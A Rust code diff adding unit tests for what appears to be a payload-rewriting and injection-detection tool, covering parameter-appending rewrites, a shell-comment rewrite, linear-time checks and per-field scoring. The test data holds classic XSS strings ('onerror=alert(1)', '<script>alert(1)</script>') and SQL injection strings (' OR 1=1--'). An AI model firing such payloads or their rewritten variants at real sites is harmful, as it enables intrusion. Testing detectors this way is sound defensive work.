             // A word with markup is skipped.
@@ -2197,6 +2556,21 @@ mod tests {
         for output in apply_all(Rewrite::Context, b"/products?id=1") {
             assert!(output == b"/products?a=1&id=1" || output == b"/products?id=1&a=1");
         }
+        // An empty value stays before what is appended to it.
+        let mut rng = Rng(2);
+        let parameters = vec![b"a=1".to_vec()];
+        let appended = (0..64)
+            .filter_map(|_| {
+                Candidate::new(b"id=").rewrite(Rewrite::Context, &mut rng, &words(), &parameters)
+            })
+            .find(|candidate| candidate.bytes == b"id=&a=1")
+            .expect("a parameter is appended");
+        assert_eq!(appended.value, 3..3);
+        let commented = appended
+            .rewrite(Rewrite::ShellCommentText, &mut rng, &words(), &parameters)
+            .expect("a comment applies");
+        assert!(commented.bytes.starts_with(b"id= #"));
+        assert!(commented.bytes.ends_with(b"&a=1"));
         // A payload without a name stays a value.
         assert_eq!(
             apply_all(Rewrite::Context, b"' OR 1=1--"),
@@ -2228,14 +2602,39 @@ mod tests {
 
     #[test]
     fn rewrites_take_linear_time() {
-        // Every position of a long tag once read the whole tag before it.
-        let mut payload = b"<img src=x onerror=alert(1) ".to_vec();
-        while payload.len() < 1 << 16 {
-            payload.extend_from_slice(b"ab ");
-        }
-        let mut rng = Rng(9);
-        for &rewrite in Rewrite::ALL {
-            let _ = Candidate::new(&payload).rewrite(rewrite, &mut rng, &words(), &[]);
+        // Payloads on which rewrites once took quadratic time: a long tag,
+        // whose every position read the tag before it, and a long word
+        // before many spaces, each of which read the words around it.
+        let shapes: [fn(usize) -> Vec<u8>; 3] = [
+            |len| {
+                let mut payload = b"<img src=x onerror=alert(1) ".to_vec();
+                payload.extend(b"ab ".iter().cycle().take(len));
+                payload
+            },
+            |len| [&b"; "[..], &vec![b'a'; len / 2], &vec![b' '; len / 2], b"b"].concat(),
+            |len| [&b"1' OR "[..], &b"a ".repeat(len / 2), b"--"].concat(),
+        ];
+        // The fastest of three runs of every rewrite.
+        let time = |payload: &[u8]| {
+            (0..3)
+                .map(|_| {
+                    let start = std::time::Instant::now();
+                    let mut rng = Rng(9);
+                    for &rewrite in Rewrite::ALL {
+                        let _ = Candidate::new(payload).rewrite(rewrite, &mut rng, &words(), &[]);
+                    }
+                    start.elapsed()
+                })
+                .min()
+                .expect("three runs")
+        };
+        for shape in shapes {
+            let (small, large) = (time(&shape(2048)), time(&shape(32768)));
+            // Linear work takes about 16 times as long, quadratic 256.
+            assert!(
+                large < small * 64 + std::time::Duration::from_millis(5),
+                "{small:?} for 2 KiB, {large:?} for 32 KiB"
+            );
         }
     }
 
@@ -2379,7 +2778,7 @@ mod tests {
     #[test]
     fn fields_are_scored_apart() {
         let detector = Detector::new();
-        let search = Search::new(&detector).fields(b'&');
+        let search = Search::new(&detector).fields(Some(b'&'));
         let input = b"page=2&q=<script>alert(1)</script>&lang=en";
         let markup = CategorySet::from(Category::MarkupInjection);
         let fields = input.split(|&byte| byte == b'&');
